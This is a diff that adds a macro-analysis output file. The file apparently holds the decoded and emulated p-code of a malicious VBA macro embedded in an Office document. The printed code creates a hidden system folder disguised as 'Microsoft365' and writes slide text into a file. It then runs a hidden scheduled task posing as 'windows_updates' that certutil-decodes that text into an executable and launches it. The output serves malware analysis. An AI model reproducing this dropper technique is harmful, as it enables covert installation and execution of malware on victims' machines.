@@ -1,0 +1,56 @@
+PCODE:project                                    , Decode          , project=1 source=word/embeddings/Microsoft_PowerPoint_97-2003_Presentation.ppt:PowerPoint Document/VbaProjectStgCompressedAtom@0x3c9cd
+PCODE:Module1                                   , Decode          , compiled_size=5171, body_size=1030, lines=43, instructions=90
+PCODE:Module1:BracnchExecution:1                , Decompiled      , Sub BracnchExecution
+PCODE:Module1:BracnchExecution:3                , Decompiled      , CheckFileInFolder()
+PCODE:Module1:BracnchExecution:4                , Decompiled      , ScheduleTask()
+PCODE:Module1:BracnchExecution:6                , Decompiled      , End Sub
+PCODE:Module1:CheckFileInFolder:7               , Decompiled      , Sub CheckFileInFolder
+PCODE:Module1:CheckFileInFolder:8               , Declaration     , folderPath As String
+PCODE:Module1:CheckFileInFolder:9               , Declaration     , fileName As String
+PCODE:Module1:CheckFileInFolder:10              , Declaration     , fullPath As String
+PCODE:Module1:CheckFileInFolder:12              , Decompiled      , folderPath = "C:\\~Microsoft365"
+PCODE:Module1:CheckFileInFolder:13              , Decompiled      , fileName = "support.txt"
+PCODE:Module1:CheckFileInFolder:14              , Decompiled      , fullPath = ((folderPath & "\\") & fileName)
+PCODE:Module1:CheckFileInFolder:15              , Decompiled      , If (Dir(fullPath) <> "") Then
+PCODE:Module1:CheckFileInFolder:16              , Decompiled      , MsgBox("File not supported!!")
+PCODE:Module1:CheckFileInFolder:17              , Decompiled      , Else
+PCODE:Module1:CheckFileInFolder:18              , Decompiled      , Textbox_reader()
+PCODE:Module1:CheckFileInFolder:19              , Decompiled      , End If
+PCODE:Module1:CheckFileInFolder:20              , Decompiled      , End Sub
+PCODE:Module1:Test:22                           , Decompiled      , Sub Test
+PCODE:Module1:Test:23                           , Declaration     , Charts_Path As String
+PCODE:Module1:Test:24                           , Decompiled      , Charts_Path = "C:\\~Microsoft365"
+PCODE:Module1:Test:25                           , Decompiled      , If (Dir(Charts_Path, vbDirectory) = "") Then
+PCODE:Module1:Test:25                           , Decompiled      , MkDir(Charts_Path)
+PCODE:Module1:Test:25                           , Decompiled      , End If
+PCODE:Module1:Test:26                           , Decompiled      , SetAttr("C:\\~Microsoft365", (vbHidden or vbSystem))
+PCODE:Module1:Test:27                           , Decompiled      , End Sub
+PCODE:Module1:Textbox_reader:28                 , Decompiled      , Sub Textbox_reader
+PCODE:Module1:Textbox_reader:29                 , Decompiled      , Test()
+PCODE:Module1:Textbox_reader:30                 , Declaration     , myInput As String
+PCODE:Module1:Textbox_reader:31                 , Decompiled      , myInput = ActivePresentation.Slides(1).Shapes(1).TextFrame.TextRange.Text
+PCODE:Module1:Textbox_reader:32                 , Decompiled      , textFile = CreateObject("Scripting.FileSystemObject").CreateTextFile("C:\\~Microsoft365\\support.txt", true)
+PCODE:Module1:Textbox_reader:33                 , Decompiled      , textFile.Write(myInput)
+PCODE:Module1:Textbox_reader:34                 , Decompiled      , textFile.Close
+PCODE:Module1:Textbox_reader:35                 , Decompiled      , End Sub
+PCODE:Module1:ScheduleTask:36                   , Decompiled      , Sub ScheduleTask
+PCODE:Module1:ScheduleTask:37                   , Declaration     , strCommand As String
+PCODE:Module1:ScheduleTask:38                   , Decompiled      , strCommand = "schtasks /create /TN windows_updates /SC ONCE /ST 11:11 /TR \"cmd /c certutil -decode C:\\~Microsoft365\\support.txt C:\\~Microsoft365\\wword.exe && C:\\~Microsoft365\\wword.exe\""
+PCODE:Module1:ScheduleTask:39                   , Decompiled      , Shell(("cmd /c " & strCommand), vbHide)
+PCODE:Module1:ScheduleTask:40                   , Decompiled      , End Sub
+PCODE:Module1:BracnchExecution:3                 , CallEvaluation    , CheckFileInFolder()
+PCODE:Module1:BracnchExecution:4                 , CallEvaluation    , ScheduleTask()
+PCODE:Module1:CheckFileInFolder:16               , HostAction        , MsgBox("File not supported!!")
+PCODE:Module1:CheckFileInFolder:18               , CallEvaluation    , Textbox_reader()
+PCODE:Module1:Test:25                            , StringValue       , Charts_Path -> "C:\\~Microsoft365"
+PCODE:Module1:Test:25                            , HostAction        , MkDir("C:\\~Microsoft365")
+PCODE:Module1:Test:26                            , PartialEvaluation , SetAttr("C:\\~Microsoft365", (vbHidden or vbSystem))
+PCODE:Module1:Textbox_reader:29                  , CallEvaluation    , Test()
+PCODE:Module1:Textbox_reader:31                  , PartialEvaluation , ActivePresentation.Slides(1).Shapes(1)
+PCODE:Module1:Textbox_reader:31                  , PartialEvaluation , ActivePresentation.Slides(1)
+PCODE:Module1:Textbox_reader:32                  , HostAction        , CreateObject("Scripting.FileSystemObject").CreateTextFile("C:\\~Microsoft365\\support.txt", true)
+PCODE:Module1:Textbox_reader:32                  , HostAction        , CreateObject("Scripting.FileSystemObject")
+PCODE:Module1:Textbox_reader:33                  , PartialEvaluation , textFile.Write(myInput)
+PCODE:Module1:Textbox_reader:34                  , PartialEvaluation , textFile.Close
+PCODE:Module1:ScheduleTask:39                    , StringValue       , strCommand -> "schtasks /create /TN windows_updates /SC ONCE /ST 11:11 /TR \"cmd /c certutil -decode C:\\~Microsoft365\\support.txt C:\\~Microsoft365\\wword.exe && C:\\~Microsoft365\\wword.exe\""
+PCODE:Module1:ScheduleTask:39                    , HostAction        , Shell("cmd /c schtasks /create /TN windows_updates /SC ONCE /ST 11:11 /TR \"\"cmd /c certutil -decode C:\\~Microsoft365\\support.txt C:\\~Microsoft365\\wword.exe && C:\\~Microsoft365\\wword.exe\"\"", vbHide)
